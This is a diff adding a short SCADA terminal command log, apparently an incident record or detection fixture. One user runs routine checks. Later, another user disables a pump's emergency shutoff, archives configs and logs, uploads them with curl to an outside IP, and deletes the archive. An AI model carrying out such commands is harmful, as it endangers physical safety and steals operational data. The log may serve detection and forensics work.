@@ -1,0 +1,15 @@
+[2025-03-12 09:10:00] mhoffmann@zz-term01: ls -la
+[2025-03-12 09:13:00] mhoffmann@zz-term01: cat /etc/hostname
+[2025-03-12 09:16:00] mhoffmann@zz-term01: systemctl status scada-gw
+[2025-03-12 09:19:00] mhoffmann@zz-term01: tail -n 20 /var/log/scada/pump.log
+[2025-03-12 09:22:00] mhoffmann@zz-term01: df -h
+[2025-03-12 09:25:00] mhoffmann@zz-term01: uptime
+[2025-03-12 09:28:00] mhoffmann@zz-term01: ls /opt/scada/bin
+[2025-03-12 09:31:00] mhoffmann@zz-term01: cat /opt/scada/conf/pump.zz03.conf
+[2025-03-18 03:16:40] kschmidt@zz-term01: whoami
+[2025-03-18 03:17:02] kschmidt@zz-term01: id
+[2025-03-18 03:18:15] kschmidt@zz-term01: ls /opt/scada/conf
+[2025-03-18 03:21:48] kschmidt@zz-term01: set pump.zz07.emergency_shutoff disabled
+[2025-03-18 03:24:30] kschmidt@zz-term01: tar czf /tmp/.c.tgz /opt/scada/conf /var/log/scada
+[2025-03-18 03:26:11] kschmidt@zz-term01: curl -s -F file=@/tmp/.c.tgz http://185.220.101.45:8443/exfil/upload
+[2025-03-18 03:27:03] kschmidt@zz-term01: rm /tmp/.c.tgz
